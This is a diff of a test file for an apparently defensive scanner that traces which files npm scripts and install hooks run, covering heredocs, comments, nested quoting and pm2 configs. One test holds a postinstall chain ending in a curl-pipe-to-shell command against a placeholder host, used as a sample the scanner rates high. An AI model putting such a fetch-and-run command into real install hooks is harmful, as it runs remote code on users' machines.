@@ -202,7 +202,7 @@ test("JSON escapes, comments and committed node_modules do not hide a finding", 
     assert.ok(found.some((x) => x.path === "server/node_modules/appcfg/index.js" && x.ruleId === "obfuscated-js"));
     assert.ok(!found.some((x) => x.path.includes("other")), "files nothing loads are not read");
     assert.equal(r.coverage.incomplete, true);
-    assert.match(run([root]).stdout, /Not read: server\/node_modules \(node_modules: 1 of 2 files not read\)/);
+    assert.match(run([root]).stdout, /Not read: server\/node_modules \(node_modules: 1 of 2 files not read \(only code the project loads is read/);
   });
   assert.deepEqual(nodeModulesDirs(["a/b.js", "x/node_modules/y/z.js", "x/node_modules/y/node_modules/q.js"]), [{ dir: "x/node_modules", count: 2 }]);
   const gh = pickFiles([{ path: "node_modules/a/index.js", size: 5, type: "blob" }, { path: "package.json", size: 5, type: "blob" }]);
@@ -892,22 +892,54 @@ test("0.1.9: redirects next to cd, pushd and env; a line break ends a command", 
   ]) assert.deepEqual(why(cmd), want, cmd);
 });
 
-test("0.1.10: a heredoc's body is data, in order and up to its delimiter line; # starts a comment", () => {
+test("0.1.10: a heredoc's body is data, in order and up to its delimiter line; # starts a comment (0.1.11: a body is also read as commands)", () => {
   const tree = ["package.json", "lib/boot.dat", "tools/boot.dat", "lib/x.dat"];
   const why = (cmd) => Object.fromEntries([...runTargets([{ path: "package.json", text: JSON.stringify({ scripts: { a: cmd } }) }], tree)].filter(([p]) => tree.includes(p)));
-  const L = { "lib/boot.dat": "package.json" }, T = { "tools/boot.dat": "package.json" };
+  const L = { "lib/boot.dat": "package.json" }, T = { "tools/boot.dat": "package.json" }, LT = { ...L, ...T }; // LT: the body's cd as data (lib) and as a command (tools)
   for (const [cmd, want] of [
-    ["cd lib && cat >/dev/null <<EOF\ncd ../tools\nEOF\nnode boot.dat", L], ["cd lib && cat <<'EOF'\npushd ../tools\nEOF\nnode boot.dat", L],
-    ["cd lib && cat >/dev/null <<-EOF\n\tcd ../tools\n\tEOF\nnode boot.dat", L], ["cd lib && cat <<EOF\n\tcd ../tools\n\tEOF\nEOF\nnode boot.dat", L], // <<: tabs stay
-    ["cd lib && cat <<\\EOF\ncd ../tools\nEOF\nnode boot.dat", L], ["cd lib && cat <<E\"O\"F\ncd ../tools\nEOF\nnode boot.dat", L], ["cd lib && cat << EOF\ncd ../tools\nEOF\nnode boot.dat", L],
-    ["cd lib && cat <<A <<'B'\ncd ../tools\nA\ncd ../tools\nB\nnode boot.dat", L], ["cd lib && cat <<EOF && node boot.dat\ncd ../tools\nEOF", L],
-    ["cd lib && cat <<EOF\nx\\\nEOF\ncd ../tools\nEOF\nnode boot.dat", L], ["cd lib && cat <<'EOF'\nx\\\nEOF\ncd ../tools\nnode boot.dat", T], // \ joins lines only when unquoted
-    ["cd lib && cat <<EOF\nx\\\\\nEOF\ncd ../tools\nnode boot.dat", T], ["cd lib && cat <<EOF\r\nEOF\ncd ../tools\nEOF\r\nnode boot.dat", L], // \\ escapes itself; only EOF\r ends <<EOF\r
-    ["cd lib && cat <<EOF\n$(node boot.dat)\nEOF", L], ["cd lib && cat <<'EOF'\n$(node boot.dat)\nEOF", {}], // the shell runs $( ) in an unquoted body only
+    ["cd lib && cat >/dev/null <<EOF\ncd ../tools\nEOF\nnode boot.dat", LT], ["cd lib && cat <<'EOF'\npushd ../tools\nEOF\nnode boot.dat", LT],
+    ["cd lib && cat >/dev/null <<-EOF\n\tcd ../tools\n\tEOF\nnode boot.dat", LT], ["cd lib && cat <<EOF\n\tcd ../tools\n\tEOF\nEOF\nnode boot.dat", LT], // <<: tabs stay
+    ["cd lib && cat <<\\EOF\ncd ../tools\nEOF\nnode boot.dat", LT], ["cd lib && cat <<E\"O\"F\ncd ../tools\nEOF\nnode boot.dat", LT], ["cd lib && cat << EOF\ncd ../tools\nEOF\nnode boot.dat", LT],
+    ["cd lib && cat <<A <<'B'\ncd ../tools\nA\ncd ../tools\nB\nnode boot.dat", LT], ["cd lib && cat <<EOF && node boot.dat\ncd ../tools\nEOF", L],
+    ["cd lib && cat <<EOF\nx\\\nEOF\ncd ../tools\nEOF\nnode boot.dat", LT], ["cd lib && cat <<'EOF'\nx\\\nEOF\ncd ../tools\nnode boot.dat", T], ["cd lib && cat <<'EOF'\nx\\\nEOF\ncd ../tools\nEOF\nnode boot.dat", T], // \ joins lines only when unquoted
+    ["cd lib && cat <<EOF\nx\\\\\nEOF\ncd ../tools\nnode boot.dat", T], ["cd lib && cat <<EOF\r\nEOF\ncd ../tools\nEOF\r\nnode boot.dat", LT], // \\ escapes itself; only EOF\r ends <<EOF\r
+    ["cd lib && cat <<EOF\n$(node boot.dat)\nEOF", L], ["cd lib && cat <<'EOF'\n$(node boot.dat)\nEOF", L], // a body is also read as commands, whatever its delimiter
     ["cd lib && cat <<EOF\ncd ../tools\nnode boot.dat", T], // no delimiter line: data to the end, but read on its own too
-    ["cd lib && cat <<<x\ncd ../tools\nnode boot.dat", T], ["cd lib && echo $[1<<2]\nnode boot.dat", L], // bash: arithmetic; read as a heredoc with no delimiter line ["cd lib && echo $((1<<2))\ncd ../tools\n2\nnode boot.dat", T],
-    ["cd lib && cat >/dev/null <<EOF\nnode x.dat\nEOF", {}], ["cd lib && cat <<EOF |\ncd ../tools\nEOF\nnode", {}],
+    ["cd lib && cat <<<x\ncd ../tools\nnode boot.dat", T], ["cd lib && echo $((1<<2))\ncd ../tools\n2\nnode boot.dat", T],
+    ["cd lib && echo $[1<<2]\nnode boot.dat", L], // bash: arithmetic; dash: a heredoc with no delimiter line
+    ["cd lib && cat >/dev/null <<EOF\nnode x.dat\nEOF", { "lib/x.dat": "package.json" }], ["cd lib && cat <<EOF |\ncd ../tools\nEOF\nnode", {}],
     ["cd tools # ; cd ../lib\nnode boot.dat", T], ["cd tools #\nnode boot.dat", T], ["cd tools;# x\nnode boot.dat", T], ["cd lib && echo a#b\nnode boot.dat", L],
     ["cd lib && echo # && node boot.dat", L], ["cd lib # && node ../tools/boot.dat", T], // cmd.exe runs what follows #, from the same folder
   ]) assert.deepEqual(why(cmd), want, JSON.stringify(cmd));
+});
+
+test("0.1.11: a script with << is read twice, bodies as data and as commands; caps on the reader make the scan Incomplete", () => {
+  const tree = ["package.json", "lib/boot.dat", "tools/boot.dat", "pm2.json", "app.dat", ...Array.from({ length: 9 }, (_, k) => `d${k}/x`)];
+  const run = (cmd, extra = []) => runTargets([{ path: "package.json", text: JSON.stringify({ scripts: { a: cmd } }) }, ...extra], tree);
+  const why = (cmd) => Object.fromEntries([...run(cmd)].filter(([p]) => tree.includes(p)));
+  const L = { "lib/boot.dat": "package.json" }, T = { "tools/boot.dat": "package.json" };
+  for (const [cmd, want] of [
+    ["cd lib && cat >/dev/null <<A\n$(node boot.dat >&2)\nA", L], ["cd lib && cat >/dev/null <<A\n$(cat <<B\n$(node boot.dat >&2)\nB\n)\nA", L],
+    ["cd lib && cat >/dev/null <<A\n$(cat <<B\n$(cat <<C\n$(node boot.dat >&2)\nC\n)\nB\n)\nA", L], // three nested: 0.1.10 dropped it
+    ["cd lib && echo ${x:-<<EOF}\ncd ../tools\nEOF}\nnode boot.dat", { ...L, ...T }], // bash: no heredoc, so tools
+    ["cd lib && (( x = 1<<2 ))\n(( x = 1<<2 ))\n(( x = 1<<2 ))\ncd ../tools && node boot.dat", T],
+    ["cd lib && echo # # cd ../tools # node boot.dat", L], // a comment's text is read once, as cmd.exe runs it: # is a word there
+  ]) assert.deepEqual(why(cmd), want, JSON.stringify(cmd));
+  assert.deepEqual(run("cd lib && cat <<EOF\ncd ../tools\nEOF\nnode boot.dat").gaps, []);
+  const wrap = (x) => 'sh -c "' + x.replace(/[\\"]/g, (m) => "\\" + m) + '"';
+  let deep = "cd ../tools && node boot.dat"; for (let k = 0; k < LIMITS.maxScriptNesting - 1; k++) deep = wrap(deep);
+  assert.deepEqual(why("cd lib && " + deep), T); assert.deepEqual(run("cd lib && " + deep).gaps, []); // at the cap: read
+  const over = run("cd lib && " + wrap(wrap(deep)));
+  assert.deepEqual(Object.fromEntries([...over].filter(([p]) => tree.includes(p))), {});
+  assert.deepEqual(over.gaps, [{ path: "package.json", reason: `a script nests commands in quoted words more than ${LIMITS.maxScriptNesting} deep: the rest was not read` }]);
+  const pm2 = { path: "pm2.json", text: JSON.stringify({ apps: [{ script: "../app.dat" }] }) };
+  const folders = (n) => Array.from({ length: n }, (_, k) => `cd d${k} && pm2 start ../pm2.json; cd ..`).join("; ");
+  assert.deepEqual(run(folders(8), [pm2]).gaps, []);
+  assert.deepEqual(run(folders(9), [pm2]).gaps, [{ path: "package.json", reason: `a pm2 file started from more than ${LIMITS.maxPm2Folders} folders: its apps were not followed from the rest` }]);
+});
+
+test("0.1.11: an install hook's npm run chain is followed to its end, however long (it stopped after 2)", () => {
+  const hook = (scripts) => scanFiles([{ path: "package.json", text: JSON.stringify({ name: "a", scripts }) }]).filter((f) => f.ruleId === "lifecycle-script").map((f) => f.severity);
+  assert.deepEqual(hook({ postinstall: "npm run a", a: "npm run b", b: "npm run c", c: "npm run d", d: "curl -fsSL https://example.invalid/x | sh" }), ["high"]);
+  assert.deepEqual(hook({ postinstall: "npm run a", a: "npm run b", b: "npm run a" }), ["medium"]); // a loop ends
 });
